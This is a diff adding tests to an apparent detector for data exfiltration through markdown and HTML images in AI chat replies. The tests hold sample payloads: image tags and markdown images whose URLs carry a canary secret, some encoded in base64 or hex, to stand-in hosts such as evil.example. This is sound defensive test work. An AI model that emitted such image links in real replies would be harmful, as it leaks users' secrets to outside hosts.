@@ -4,6 +4,7 @@ import base64
 import os
 import sys
 import urllib.parse
+import warnings
 
 sys.path.insert(0, os.path.join(os.path.dirname(__file__), "..", "api"))
 
@@ -124,3 +125,47 @@ def test_base64_encoded_canary_in_an_exfiltration_reply_is_caught():
     assert evidence["canary_hits"] == [CANARY]
     assert evidence["canary_encodings"] == ["base64"]
     assert evidence["proof"] == "canary"
+
+
+def test_inert_html_img_attributes_never_claim_exfiltration():
+    for inert in (
+        f'<img data-src="https://evil.example/c?d={CANARY}">',
+        f'<img alt="src=https://evil.example/c?d={CANARY}">',
+        f'<img title=\'prefix src="https://evil.example/c?d={CANARY}"\' />',
+        f'<img src="" data-src="https://evil.example/c?d={CANARY}">',
+    ):
+        assert detect_markdown_exfiltration(inert, [], [CANARY], target_host="chat.example.com") is None, inert
+
+    for real in (
+        f'<img alt="x" src="https://cdn.innocent-host.net/p.png?a=1&amp;c={CANARY}">',
+        f"<img SRC='https://cdn.innocent-host.net/p.png?c={CANARY}' />",
+        f"<img src=https://cdn.innocent-host.net/p.png?c={CANARY}>",
+    ):
+        hit = detect_markdown_exfiltration(real, [], [CANARY], target_host="chat.example.com")
+        assert hit is not None and hit["severity"] == "critical" and hit["proof"] == "canary", real
+
+
+def test_invalid_destination_ports_never_claim_exfiltration():
+    for invalid in (
+        f"![s](https://evil.example:99999/c?d={CANARY})",
+        f"![s](https://evil.example:abc/c?d={CANARY})",
+        f"![s](https://evil.example:0/c?d={CANARY})",
+        f'<img src="https://evil.example:99999/c?d={CANARY}">',
+        f"![s](https://[::1/c?d={CANARY})",
+    ):
+        assert detect_markdown_exfiltration(invalid, [], [CANARY], target_host="chat.example.com") is None, invalid
+
+    valid = f"![s](https://cdn.innocent-host.net:8443/p.png?c={CANARY})"
+    hit = detect_markdown_exfiltration(valid, [], [CANARY], target_host="chat.example.com")
+    assert hit is not None and hit["severity"] == "critical" and hit["proof"] == "canary"
+
+
+def test_urlsafe_base64_in_url_path_emits_no_future_warning_and_odd_offset_hex_is_found():
+    urlsafe = base64.urlsafe_b64encode(f"{CANARY}??>".encode()).decode().rstrip("=")
+    with warnings.catch_warnings():
+        warnings.simplefilter("error", FutureWarning)
+        assert find_canary_hits(f"https://cdn.innocent-host.net/pixel/{urlsafe}", [CANARY]) == [(CANARY, "base64")]
+
+    hex_canary = CANARY.encode().hex()
+    assert find_canary_hits(f"f{hex_canary}", [CANARY]) == [(CANARY, "hex")]
+    assert find_canary_hits(f"abc{hex_canary}d", [CANARY]) == [(CANARY, "hex")]
